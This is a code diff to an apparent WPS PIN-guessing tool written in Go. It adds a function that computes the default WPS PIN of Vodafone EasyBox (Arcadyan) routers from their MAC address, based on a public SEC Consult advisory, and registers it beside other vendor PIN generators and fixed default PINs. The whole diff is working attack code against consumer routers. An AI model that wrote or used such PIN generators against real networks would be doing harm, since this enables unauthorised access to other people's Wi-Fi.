@@ -32,6 +32,7 @@ var algoList = []wpsAlgo{
 	{"pinDLink1", "D-Link PIN +1", algoMAC, pinDLink1},
 	{"pinASUS", "ASUS PIN", algoMAC, pinASUS},
 	{"pinAirocon", "Airocon Realtek", algoMAC, pinAirocon},
+	{"pinArcadyan", "Arcadyan EasyBox", algoMAC, pinArcadyan},
 	{"pinEmpty", "Empty PIN", algoEmpty, static(0)},
 	{"pinCisco", "Cisco", algoStatic, static(1234567)},
 	{"pinBrcm1", "Broadcom 1", algoStatic, static(2017252)},
@@ -91,6 +92,46 @@ func pinASUS(mac *NetworkAddress) int64 {
 	}
 	v, _ := strconv.ParseInt(sb.String(), 10, 64)
 	return v
+}
+
+// pinArcadyan implements the Vodafone EasyBox (Arcadyan/Astoria) default WPS PIN
+// derivation, as disclosed by Stefan Viehböck (SEC Consult SA-20130805-0).
+// The serial number suffix is the last 4 hex digits of the MAC as decimal,
+// zero-padded to 5 digits.
+func pinArcadyan(mac *NetworkAddress) int64 {
+	b := mac.macBytes()
+	// mac_int[i] = int(mac_str[i], 16): each of the 12 hex characters.
+	m := []int{
+		(b[0] >> 4) & 0xF, b[0] & 0xF,
+		(b[1] >> 4) & 0xF, b[1] & 0xF,
+		(b[2] >> 4) & 0xF, b[2] & 0xF,
+		(b[3] >> 4) & 0xF, b[3] & 0xF,
+		(b[4] >> 4) & 0xF, b[4] & 0xF,
+		(b[5] >> 4) & 0xF, b[5] & 0xF,
+	}
+	// sn = 'R----%05i' % int(mac_str[8:12], 16) -> 5 decimal digits.
+	snDigits := [5]int{}
+	n := (b[4] << 8) | b[5]
+	for i := 0; i < 5; i++ {
+		snDigits[4-i] = n % 10
+		n /= 10
+	}
+	k1 := (snDigits[1] + snDigits[2] + m[10] + m[11]) & 0xF
+	k2 := (snDigits[3] + snDigits[4] + m[8] + m[9]) & 0xF
+	hpin := [7]int{
+		k1 ^ snDigits[4],
+		k1 ^ snDigits[3],
+		k2 ^ m[9],
+		k2 ^ m[10],
+		m[10] ^ snDigits[4],
+		m[11] ^ snDigits[3],
+		k1 ^ snDigits[2],
+	}
+	var pin int64
+	for _, d := range hpin {
+		pin = pin*16 + int64(d)
+	}
+	return pin % 10000000
 }
 
 func pinAirocon(mac *NetworkAddress) int64 {
